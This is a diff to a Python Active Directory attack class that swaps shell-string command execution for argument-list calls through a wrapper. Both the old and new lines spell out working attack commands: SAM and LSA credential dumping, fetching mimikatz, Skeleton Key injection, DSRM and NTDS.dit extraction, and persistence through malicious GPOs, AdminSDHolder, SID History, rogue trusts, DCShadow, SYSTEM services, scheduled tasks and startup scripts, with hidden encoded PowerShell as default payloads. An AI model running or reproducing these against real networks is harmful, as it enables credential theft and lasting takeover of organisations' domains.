@@ -221,11 +221,10 @@ class ADAttack:
         target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Attempting SAM dump on {target}")
         if username and password:
-            output = self.run_command(
-                f"smbclient //{target}/ADMIN$ -U '{username}%{password}' -c 'ls' 2>/dev/null || "
-                f"smbclient //{target}/C$ -U '{username}%{password}' -c 'ls' 2>/dev/null || "
-                f"[!] Could not access admin shares",
-                timeout=30
+            output = safe_exec.run_first(
+                [["smbclient", f"//{target}/ADMIN$", "-U", f"{username}%{password}", "-c", "ls"],
+                 ["smbclient", f"//{target}/C$", "-U", f"{username}%{password}", "-c", "ls"]],
+                fallback="[!] Could not access admin shares", timeout=30
             )
         else:
             output = safe_exec.sh_text(
@@ -426,18 +425,16 @@ class ADAttack:
         target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Extracting credentials on {target}")
         if username and password:
-            output = self.run_command(
-                f"smbclient //{target}/ADMIN$ -U '{username}%{password}' "
-                f"-c 'prompting off;recurse;cd Windows;cd Temp;get mimikatz.exe' 2>/dev/null || "
-                f"[!] Could not deploy extraction tool",
-                timeout=30
+            output = safe_exec.run_or(
+                ["smbclient", f"//{target}/ADMIN$", "-U", f"{username}%{password}",
+                 "-c", "prompting off;recurse;cd Windows;cd Temp;get mimikatz.exe"],
+                fallback="[!] Could not deploy extraction tool", timeout=30
             )
         else:
-            output = self.run_command(
-                f"lsassy {username}:{password}@{target} 2>/dev/null || "
-                f"crackmapexec smb {target} -u {username} -p '{password}' --lsa 2>/dev/null || "
-                f"[!] Credentials required for credential extraction",
-                timeout=60
+            output = safe_exec.run_first(
+                [["lsassy", f"{username}:{password}@{target}"],
+                 ["crackmapexec", "smb", f"{target}", "-u", f"{username}", "-p", f"{password}", "--lsa"]],
+                fallback="[!] Credentials required for credential extraction", timeout=60
             )
         self.results['mimikatz_dump'] = output
         return output
@@ -708,16 +705,16 @@ class ADAttack:
         target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] RDP lateral movement to {target}")
         if domain:
-            output = self.run_command(
-                f"xfreerdp /v:{target} /u:{username} /p:{password} /d:{domain} /cert-ignore /v:quiet 2>&1 || "
-                f"[!] RDP connection initiated (check session)",
-                timeout=30
+            output = safe_exec.run_or(
+                ["xfreerdp", f"/v:{target}", f"/u:{username}", f"/p:{password}",
+                 f"/d:{domain}", "/cert-ignore", "/v:quiet"],
+                fallback="[!] RDP connection initiated (check session)", timeout=30
             )
         else:
-            output = self.run_command(
-                f"xfreerdp /v:{target} /u:{username} /p:{password} /cert-ignore /v:quiet 2>&1 || "
-                f"[!] RDP connection initiated (check session)",
-                timeout=30
+            output = safe_exec.run_or(
+                ["xfreerdp", f"/v:{target}", f"/u:{username}", f"/p:{password}",
+                 "/cert-ignore", "/v:quiet"],
+                fallback="[!] RDP connection initiated (check session)", timeout=30
             )
         self.results['rdp'] = output
         return output
@@ -869,9 +866,9 @@ class ADAttack:
         """Attempt Skeleton Key injection (requires DA)"""
         target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Attempting Skeleton Key injection on {target}")
-        output = self.run_command(
-            f"lsassy {username}:{password}@{target} --skeleton-key 2>/dev/null || "
-            f"[!] Skeleton Key requires LSASS access and elevated privileges",
+        output = safe_exec.run_or(
+            ["lsassy", f"{username}:{password}@{target}", "--skeleton-key"],
+            fallback="[!] Skeleton Key requires LSASS access and elevated privileges",
             timeout=30
         )
         self.results['skeleton_key'] = output
@@ -881,9 +878,9 @@ class ADAttack:
         """Extract DSRM password for DC recovery persistence"""
         target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Extracting DSRM password from {target}")
-        output = self.run_command(
-            f"secretsdump.py {username}:{password}@{target} -just-dc-user 'DsrmAdmin' 2>/dev/null || "
-            f"[!] DSRM extraction requires domain admin privileges",
+        output = safe_exec.run_or(
+            ["secretsdump.py", f"{username}:{password}@{target}", "-just-dc-user", "DsrmAdmin"],
+            fallback="[!] DSRM extraction requires domain admin privileges",
             timeout=30
         )
         self.results['dsrm'] = output
@@ -899,11 +896,10 @@ class ADAttack:
             command="powershell -ep bypass -w hidden -enc <base64>"):
         """Create malicious GPO for persistence"""
         self.log(f"[*] Creating malicious GPO {gpo_name}")
-        output = self.run_command(
-            f"addGPO.py {domain}/{username}:{password} -gpo '{gpo_name}' "
-            f"-dc-ip {target} -command '{command}' 2>/dev/null || "
-            f"[!] GPO creation requires domain admin privileges",
-            timeout=60
+        output = safe_exec.run_or(
+            ["addGPO.py", f"{domain}/{username}:{password}", "-gpo", f"{gpo_name}",
+             "-dc-ip", f"{target}", "-command", f"{command}"],
+            fallback="[!] GPO creation requires domain admin privileges", timeout=60
         )
         self.results['malicious_gpo'] = output
         return output
@@ -912,11 +908,11 @@ class ADAttack:
         """Add user to AdminSDHolder for protected persistence"""
         target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Adding {target_user} to AdminSDHolder ACL")
-        output = self.run_command(
-            f"aclpwn.py -f {username} -d {domain} -p '{password}' -r -t {target_user} "
-            f"-d {domain} --restore /tmp/aclpwn.restore 2>/dev/null || "
-            f"[!] AdminSDHolder modification requires domain admin",
-            timeout=60
+        output = safe_exec.run_or(
+            ["aclpwn.py", "-f", f"{username}", "-d", f"{domain}", "-p", f"{password}",
+             "-r", "-t", f"{target_user}", "-d", f"{domain}",
+             "--restore", "/tmp/aclpwn.restore"],
+            fallback="[!] AdminSDHolder modification requires domain admin", timeout=60
         )
         self.results['adminsdholder'] = output
         return output
@@ -931,10 +927,10 @@ class ADAttack:
             fake_sid="S-1-5-21-FAKE-SID"):
         """Inject SID History for persistence"""
         self.log(f"[*] Injecting SID History for {target_user}")
-        output = self.run_command(
-            f"sidHistory.py {domain}/{username}:{password} {target_user} -sid {fake_sid} -dc-ip {target} 2>/dev/null || "
-            f"[!] SID History injection requires enterprise admin",
-            timeout=30
+        output = safe_exec.run_or(
+            ["sidHistory.py", f"{domain}/{username}:{password}", f"{target_user}",
+             "-sid", f"{fake_sid}", "-dc-ip", f"{target}"],
+            fallback="[!] SID History injection requires enterprise admin", timeout=30
         )
         self.results['sid_history'] = output
         return output
@@ -943,11 +939,10 @@ class ADAttack:
         """Create malicious domain trust"""
         target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Creating trust to {trusted_domain}")
-        output = self.run_command(
-            f"netdom trust {domain} /domain:{trusted_domain} /add /user:{username} /password:'{password}' "
-            f"/forest:yes /transitive:yes 2>/dev/null || "
-            f"[!] Trust creation requires enterprise admin",
-            timeout=30
+        output = safe_exec.run_or(
+            ["netdom", "trust", f"{domain}", f"/domain:{trusted_domain}", "/add",
+             f"/user:{username}", f"/password:{password}", "/forest:yes", "/transitive:yes"],
+            fallback="[!] Trust creation requires enterprise admin", timeout=30
         )
         self.results['trust_persist'] = output
         return output
@@ -956,11 +951,10 @@ class ADAttack:
         """Register rogue DC via DCShadow"""
         target = safe_exec.validate_arg(target, field="target")
         self.log("[*] Attempting DCShadow registration")
-        output = self.run_command(
-            f"dcshadow.py {domain}/{username}:{password} -dc-ip {target} "
-            f"--name {rogue_dc} 2>/dev/null || "
-            f"[!] DCShadow requires SYSTEM privileges and forest admin",
-            timeout=30
+        output = safe_exec.run_or(
+            ["dcshadow.py", f"{domain}/{username}:{password}", "-dc-ip", f"{target}",
+             "--name", f"{rogue_dc}"],
+            fallback="[!] DCShadow requires SYSTEM privileges and forest admin", timeout=30
         )
         self.results['dcshadow'] = output
         return output
@@ -974,11 +968,10 @@ class ADAttack:
             command="C:\\Windows\\System32\\cmd.exe"):
         """Create malicious Windows service"""
         self.log(f"[*] Creating malicious service {service_name} on {target}")
-        output = self.run_command(
-            f"smbexec.py {username}:{password}@{target} "
-            f"'sc create {service_name} binPath= \"{command}\" start= auto obj= LocalSystem' 2>/dev/null || "
-            f"[!] Service creation failed",
-            timeout=30
+        remote = f'sc create {service_name} binPath= "{command}" start= auto obj= LocalSystem'
+        output = safe_exec.run_or(
+            ["smbexec.py", f"{username}:{password}@{target}", remote],
+            fallback="[!] Service creation failed", timeout=30
         )
         self.results['malicious_service'] = output
         return output
@@ -993,11 +986,11 @@ class ADAttack:
             command="powershell -ep bypass -w hidden -enc <base64>"):
         """Create scheduled task with payload"""
         self.log(f"[*] Creating scheduled task {task_name} on {target}")
-        output = self.run_command(
-            f"smbexec.py {username}:{password}@{target} "
-            f"'schtasks /create /tn {task_name} /tr \"{command}\" /sc daily /st {trigger_time} /ru SYSTEM /f' 2>/dev/null || "
-            f"[!] Task creation failed",
-            timeout=30
+        remote = (f'schtasks /create /tn {task_name} /tr "{command}" '
+                  f'/sc daily /st {trigger_time} /ru SYSTEM /f')
+        output = safe_exec.run_or(
+            ["smbexec.py", f"{username}:{password}@{target}", remote],
+            fallback="[!] Task creation failed", timeout=30
         )
         self.results['persist_task'] = output
         return output
@@ -1011,11 +1004,11 @@ class ADAttack:
             command="Start-Process C:\\Windows\\System32\\cmd.exe"):
         """Create startup script for persistence"""
         self.log(f"[*] Creating startup script on {target}")
-        output = self.run_command(
-            f"smbexec.py {username}:{password}@{target} "
-            f"'echo {command} > C:\\Windows\\Start Menu\\Programs\\Startup\\{script_name}' 2>/dev/null || "
-            f"[!] Startup script creation failed",
-            timeout=30
+        remote = (f"echo {command} > "
+                  f"C:\\Windows\\Start Menu\\Programs\\Startup\\{script_name}")
+        output = safe_exec.run_or(
+            ["smbexec.py", f"{username}:{password}@{target}", remote],
+            fallback="[!] Startup script creation failed", timeout=30
         )
         self.results['startup_script'] = output
         return output
@@ -1029,11 +1022,11 @@ class ADAttack:
             iso_path="C:\\temp\\payload.iso"):
         """Create VM snapshot for hypervisor persistence"""
         self.log("[*] Creating VM snapshot backdoor")
-        output = self.run_command(
-            f"smbexec.py {username}:{password}@{target} "
-            f"'powershell -Command \"Get-VM | Checkpoint-VM -SnapshotName \\\"Before-Maintenance\\\"' 2>/dev/null || "
-            f"[!] Requires Hyper-V admin access",
-            timeout=30
+        remote = ('powershell -Command "Get-VM | Checkpoint-VM '
+                  '-SnapshotName \\"Before-Maintenance\\"')
+        output = safe_exec.run_or(
+            ["smbexec.py", f"{username}:{password}@{target}", remote],
+            fallback="[!] Requires Hyper-V admin access", timeout=30
         )
         self.results['hypervisor_persist'] = output
         return output
@@ -1042,10 +1035,10 @@ class ADAttack:
         """Extract NTDS.dit for offline persistence"""
         target = safe_exec.validate_arg(target, field="target")
         self.log(f"[*] Extracting NTDS.dit from {target}")
-        output = self.run_command(
-            f"secretsdump.py {username}:{password}@{target} -just-dc -ntds {backup_path}ntds.dit 2>/dev/null || "
-            f"[!] NTDS extraction requires domain admin and DC access",
-            timeout=120
+        output = safe_exec.run_or(
+            ["secretsdump.py", f"{username}:{password}@{target}", "-just-dc",
+             "-ntds", f"{backup_path}ntds.dit"],
+            fallback="[!] NTDS extraction requires domain admin and DC access", timeout=120
         )
         self.results['ntds_backup'] = output
         return output
